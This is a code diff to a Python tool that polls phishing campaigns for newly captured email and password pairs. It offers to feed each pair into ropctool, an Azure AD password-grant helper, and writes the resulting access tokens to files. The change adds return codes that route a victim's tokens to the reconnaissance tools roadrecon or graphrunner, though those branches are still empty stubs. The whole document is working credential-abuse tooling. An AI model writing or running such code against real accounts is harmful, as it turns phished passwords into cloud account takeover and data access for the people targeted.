@@ -15,10 +15,11 @@ urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 SEEN = set()
 
 def process_ropc_result(result, email, password):
+    ret = -1
     if not result:
         # empty dict -- this probably means creds failed
-        print("[!] No data returned from ropctool -- probably bad credentials.")
-        return -1
+        print("[!] No data returned from ropctool -- probably bad credentials or ROPC not allowed.")
+        return ret
     else:
         # return codes --
         # graph.windows.net but no graph.microsoft.com -- 1
@@ -38,8 +39,21 @@ def process_ropc_result(result, email, password):
                     outfile.write(token)
                 print(f"[+] Wrote {token_type} to {file_name}")
 
-    # TODO: figure out what to return for scopes
-    return 0
+        # this is kinda dumb, probably a better way to encode the scopes and how they are processed
+        if "graph.windows.net" in result.keys() and "graph.microsoft.com" in result.keys():
+            # roadrecon + graphrunner case
+            ret = 3
+        elif "graph.windows.net" in result.keys() and "graph.microsoft.com" not in result.keys():
+            # roadrecon case
+            ret = 1
+        elif "graph.windows.net" not in result.keys() and "graph.microsoft.com" in result.keys():
+            # graphrunner case
+            ret = 2
+        else:
+            # neither of these scopes are available - probably shouldn't be here, but fail somehow
+            ret = -2
+
+    return ret
 
 def find_active_campaigns(session, api_url, search_term):
     resp = session.get(
@@ -80,7 +94,14 @@ def poll_campaign(session, api_url, campaign_id, do_ropc):
             choice = input(f"[**] Run ropctool? {email} / {password}\t(y/N) ")
             if "y" in choice.lower():
                 result = ropctool.run(email, password)
-                process_ropc_result(result, email, password)
+                ret_code = process_ropc_result(result, email, password)
+
+                if ret_code == 1 or ret_code == 3:
+                    # roadrecon
+                    pass
+                if ret_code == 2 or ret_code == 3:
+                    # graphrunner
+                    pass
 
     # not using tabulate here so that alignment stays consistent between different campaigns
     for email, password, timestamp in new_creds:
